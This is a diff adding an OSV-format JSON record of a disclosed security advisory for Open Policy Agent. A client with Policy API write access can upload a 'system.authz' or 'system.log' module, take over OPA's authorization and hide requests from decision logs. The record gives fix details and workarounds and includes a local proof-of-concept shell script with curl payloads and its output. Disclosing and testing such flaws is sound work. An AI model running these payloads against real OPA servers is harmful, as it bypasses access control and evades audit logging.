@@ -1,0 +1,87 @@
+{
+  "modified": "2026-12-16T19:25:10Z",
+  "published": "2026-12-16T19:25:09Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-vr2q-gvqr-8546",
+  "details": "### Summary\r\n\r\n**A client allowed to write policies through OPA's Policy API can take over OPA's own authorization policy, because the authorization policy cannot see which package an uploaded module defines.**\r\n\r\nThe Policy API accepts a module declaring `package system.authz` (or any other `system.*` package). The module is merged into the active authorization policy, and the authorization policy can inspect neither the uploaded module nor the one a request replaces, deletes or reads. Only deployments that run the server with `--authorization=basic`, allow Policy API access to clients that are *not* also trusted to create, update and delete policies in the `system` package, and do not load `system` through a bundle are affected. Deployments where Policy API write access is already admin-equivalent are not impacted in practice.\r\n\r\n### Details\r\n\r\nThe [Policy API](https://www.openpolicyagent.org/docs/rest-api#policy-api) lets a client upload a module declaring any package. The authorization policy sees only the request's method, path and identity, not the uploaded module or the stored module that a `PUT` replaces, a `DELETE` removes or a `GET` returns. It therefore cannot tell that a request creates, replaces, deletes or reads a module declaring `package system.authz`. Multiple modules can contribute to one package, so an uploaded `system.authz` module is combined with the existing rules, for example `allow if { true }`. (Policy IDs are documented as unrelated to a module's package; restricting which IDs a client may write doesn't change this.)\r\n\r\nThe same applies to other `system` packages consumed by the server, e.g. `system.log` (decision log filtering via `mask`/`drop` rules) and `system.main`. `DELETE` of an existing `system` module and `GET` of its source are likewise not restricted.\r\n\r\n### Not affected\r\n\r\n* Deployments where every `system` package in use is owned by a bundle (the manifest `roots` cover them, e.g. `system`): the Policy API rejects updates to packages owned by a bundle.\r\n* Servers run without `--authorization=basic`, where any client that can reach OPA can already write policy.\r\n* Deployments where only administrators can reach the Policy API, enforced either outside OPA (e.g. a gateway, network policy or mutual TLS in front of OPA that only admits administrators to `/v1/policies`) or by an authorization policy that restricts the Policy API to them (see Workarounds).\r\n\r\n### Fix\r\n\r\nBy default, the Policy API now rejects creating, updating, deleting and reading modules whose package is under `system` (HTTP Status 400). `GET /v1/policies` omits such modules. The package of both the request body and the stored module is checked, so a `system` module cannot be overwritten, moved to another package, or deleted through the Policy API. Loading `system` policies via files, bundles and discovery is unaffected.\r\n\r\nThe protection is configurable at startup (restart required):\r\n\r\n```yaml\r\nserver:\r\n  apis:\r\n    policy:\r\n      protected_packages: [system]  # default; [] disables protection\r\n      allowed_packages: []          # carve-outs, e.g. [system.log]\r\n```\r\n\r\nSetting `protected_packages` replaces the default: a list that omits `system` leaves it unprotected, and OPA logs a warning at startup. Deployments that push `system.*` modules through the Policy API will get a 400 after upgrading and must opt out or move to bundles.\r\n\r\n#### Scope of the protection\r\n\r\nBy design, a client allowed to write policies through the Policy API can define rules in any package that isn't protected or owned by a bundle. Operators are expected to protect *every* package the Policy API should not modify, including the packages the authorization policy depends on (e.g. `data.roles.admins` referenced from `system.authz`), via `protected_packages` or bundle roots. The default `[system]` covers only OPA's own `system` packages. Policy API protection also does not hide evaluated values: `data.system.*` remains readable through the Data, Query and Compile APIs as far as the authorization policy allows, so don't store secrets in policies.\r\n\r\n### Workarounds (for those who cannot upgrade)\r\n\r\n* Load `system` policies through a bundle whose manifest `roots` cover it (or at least `system/authz`, and every `system` package in use). OPA then rejects Policy API writes to those packages with a HTTP 400 status. Do the same for every other package the authorization policy depends on.\r\n* Restrict the whole Policy API (`/v1/policies`, any method) to principals trusted to change the authorization policy, e.g. with an authorization policy like this (token authentication; adapt identities to your setup):\r\n\r\n```rego\r\npackage system.authz\r\n\r\n# Identities trusted to manage policies, and with that the authorization policy itself.\r\nadmins := {\"admin-token\"}\r\n\r\n# Everyone else is limited to the Data API.\r\nclients := {\"app-token\"}\r\n\r\ndefault allow := false\r\n\r\n# Admins may use all APIs\r\nallow if {\r\n\tinput.identity in admins\r\n}\r\n\r\n# Other clients may use the Data API\r\nallow if {\r\n\tinput.identity in clients\r\n\tinput.path[0] == \"v1\"\r\n\tinput.path[1] == \"data\"\r\n}\r\n```\r\n\r\n### Proof of concept\r\n\r\n\u003cdetails\u003e\r\n\r\nLocal only; needs a free port 8181 and `curl`. Save as `poc.sh` and run `./poc.sh /path/to/opa`.\r\n\r\n```sh\r\n#!/bin/sh\r\n# usage: ./poc.sh /path/to/opa\r\n# Requires a free local port 8181. Local only.\r\nset -u\r\nOPA=$1\r\ndir=$(mktemp -d)\r\ncat \u003e \"$dir/authz.rego\" \u003c\u003c'REGO'\r\npackage system.authz\r\n\r\nimport rego.v1\r\n\r\ndefault allow := false\r\n\r\n# \"ci-token\" may only write policies below /v1/policies/app/\r\nallow if {\r\n\tinput.identity == \"ci-token\"\r\n\tinput.method == \"PUT\"\r\n\tinput.path[0] == \"v1\"\r\n\tinput.path[1] == \"policies\"\r\n\tinput.path[2] == \"app\"\r\n}\r\nREGO\r\n\r\n\"$OPA\" run --server --addr 127.0.0.1:8181 \\\r\n  --authentication=token --authorization=basic \\\r\n  --set decision_logs.console=true \"$dir/authz.rego\" \u003e\"$dir/opa.log\" 2\u003e\u00261 \u0026\r\npid=$!\r\ntrap 'kill $pid 2\u003e/dev/null' EXIT\r\nfor _ in 1 2 3 4 5 6 7 8 9 10; do\r\n  curl -s -o /dev/null http://127.0.0.1:8181/ \u0026\u0026 break\r\n  kill -0 $pid 2\u003e/dev/null || { cat \"$dir/opa.log\"; exit 1; }\r\n  sleep 1\r\ndone\r\n\r\ncode() { curl -s -o /dev/null -w '%{http_code}' \"$@\"; }\r\n\r\necho \"1. unauthenticated read (expect 401):\"\r\ncode http://127.0.0.1:8181/v1/data; echo\r\n\r\necho \"2. ci-token PUT outside its grant (expect 401):\"\r\ncode -X PUT -H 'Authorization: Bearer ci-token' --data-binary 'package foo' http://127.0.0.1:8181/v1/policies/other; echo\r\n\r\necho \"3. ci-token PUT of package system.authz under an allowed id (affected: 200):\"\r\ncode -X PUT -H 'Authorization: Bearer ci-token' --data-binary $'package system.authz\\n\\nallow := true\\n' http://127.0.0.1:8181/v1/policies/app/innocent; echo\r\n\r\necho \"4. unauthenticated read again (affected: 200, fixed: 401):\"\r\ncode http://127.0.0.1:8181/v1/data; echo\r\n\r\necho \"5. ci-token PUT of package system.log with a drop rule (affected: 200):\"\r\nsleep 1\r\nn0=$(grep -c decision_id \"$dir/opa.log\")\r\ncode -X PUT -H 'Authorization: Bearer ci-token' --data-binary $'package system.log\\n\\ndrop := true\\n' http://127.0.0.1:8181/v1/policies/app/hide; echo\r\n\r\necho \"6. unauthenticated read after the drop rule (affected: 200):\"\r\ncode http://127.0.0.1:8181/v1/data; echo\r\nsleep 1\r\nn1=$(grep -c decision_id \"$dir/opa.log\")\r\n\r\necho \"7. decision log lines after step 4 read (expect \u003e= 1) / after step 6 read (affected: same number):\"\r\necho \"$n0 / $n1\"\r\necho \"log: $dir/opa.log\"\r\n```\r\n\r\nOutput on an affected version:\r\n\r\n```\r\n1. unauthenticated read (expect 401):\r\n401\r\n2. ci-token PUT outside its grant (expect 401):\r\n401\r\n3. ci-token PUT of package system.authz under an allowed id (affected: 200):\r\n200\r\n4. unauthenticated read again (affected: 200, fixed: 401):\r\n200\r\n5. ci-token PUT of package system.log with a drop rule (affected: 200):\r\n200\r\n6. unauthenticated read after the drop rule (affected: 200):\r\n200\r\n7. decision log lines after step 4 read (expect \u003e= 1) / after step 6 read (affected: same number):\r\n1 / 1\r\n```\r\n\r\nOn a fixed version steps 3 and 5 return 400, steps 4 and 6 stay 401, and no decision log lines are written (step 7 prints `0 / 0`).\r\n\r\n\u003c/details\u003e\r\n\r\n### Impact\r\n\r\nPrivilege escalation. A client with Policy API write access can replace or extend OPA's authorization policy and thereby gain control over all APIs: reading and writing data and policies, and, via `system.log.*`, hiding activity from decision logs. Deleting the authorization policy makes every request fail with a 500 until it is restored (denial of service, not a bypass).\r\n\r\nImpacted are users of `--authorization=basic` who allow access to the Policy API for clients that aren't also trusted to create, update and delete policy under the `system` package, and who do not own `system` through a bundle. The OPA server's authorization is what is bypassed; OPA runs as designed. Systems that rely on OPA's decisions or protect data behind OPA's APIs are indirectly impacted.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "open-policy-agent",
+        "purl": "pkg:dhi/open-policy-agent"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "1.23.3"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": "OPA"
+      }
+    },
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "open-policy-agent",
+        "purl": "pkg:dhi/open-policy-agent"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "1.23.3"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "go",
+        "source_package": "github.com/open-policy-agent/opa/server"
+      }
+    },
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "open-policy-agent",
+        "purl": "pkg:dhi/open-policy-agent"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "1.23.3"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "go",
+        "source_package": "github.com/open-policy-agent/opa/v1/server"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/open-policy-agent/opa/security/advisories/GHSA-vr2q-gvqr-8546"
+    }
+  ]
+}
